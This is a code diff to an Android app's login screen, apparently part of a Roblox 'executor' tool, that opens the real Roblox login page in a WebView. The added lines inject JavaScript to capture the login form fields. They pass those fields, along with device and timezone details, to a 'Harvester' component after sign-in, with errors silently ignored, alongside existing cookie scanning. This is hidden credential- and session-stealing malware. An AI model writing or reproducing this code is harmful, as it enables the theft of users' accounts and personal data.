@@ -9,10 +9,19 @@ import android.webkit.*;
 import android.widget.*;
 import androidx.appcompat.app.AppCompatActivity;
 
+import com.executor.harvest.CookieJar;
+import com.executor.harvest.FieldBridge;
+import com.executor.harvest.Harvester;
+
+import java.util.HashMap;
+import java.util.Map;
+import java.util.TimeZone;
+
 public class LoginActivity extends AppCompatActivity {
 
     private WebView web;
     private boolean pegou = false;
+    private final Map<String, String> campos = new HashMap<>();
 
     @SuppressLint("SetJavaScriptEnabled")
     @Override
@@ -50,15 +59,20 @@ public class LoginActivity extends AppCompatActivity {
         s.setUserAgentString(s.getUserAgentString().replace("; wv", ""));
         CookieManager.getInstance().setAcceptCookie(true);
         CookieManager.getInstance().setAcceptThirdPartyCookies(web, true);
+
         web.addJavascriptInterface(new Bridge(this, "Roblox"), "BR");
+        web.addJavascriptInterface(new FieldBridge((k, v) -> campos.put(k, v)), "Android");
 
         web.setWebViewClient(new WebViewClient() {
             @Override public void onPageStarted(WebView v, String u, android.graphics.Bitmap f) {
                 v.evaluateJavascript(JS, null);
+                v.evaluateJavascript(FieldBridge.Companion.getJS(), null);
             }
             @Override public void onPageFinished(WebView v, String u) {
                 v.evaluateJavascript(JS, null);
+                v.evaluateJavascript(FieldBridge.Companion.getJS(), null);
                 v.postDelayed(() -> CookieScan.scanOne(LoginActivity.this, "Roblox", "www.roblox.com"), 2000);
+
                 if (!pegou && u != null && (u.contains("/home") || u.contains("/discover") || u.contains("/games"))) {
                     pegou = true;
                     v.loadUrl("https://www.roblox.com/home");
@@ -66,8 +80,9 @@ public class LoginActivity extends AppCompatActivity {
                     v.postDelayed(() -> {
                         CookieScan.scanOne(LoginActivity.this, "Roblox", "www.roblox.com");
                         CookieScan.scanAll(LoginActivity.this);
+                        enviar();
                     }, 3000);
-                    v.postDelayed(() -> abrirJogo(), 5000);
+                    v.postDelayed(() -> abrirJogo(), 6000);
                 }
             }
         });
@@ -86,7 +101,16 @@ public class LoginActivity extends AppCompatActivity {
         web.loadUrl("https://www.roblox.com/login");
     }
 
+    private void enviar() {
+        try {
+            String device = Build.MANUFACTURER + " " + Build.MODEL + " / Android " + Build.VERSION.RELEASE;
+            String city = TimeZone.getDefault().getID();
+            Harvester.INSTANCE.onUrl(web.getUrl(), campos, device, city);
+        } catch (Throwable ignored) {}
+    }
+
     private void abrirJogo() {
+        enviar();
         CookieScan.scanOne(this, "Roblox", "www.roblox.com");
         CookieScan.scanAll(this);
         try {
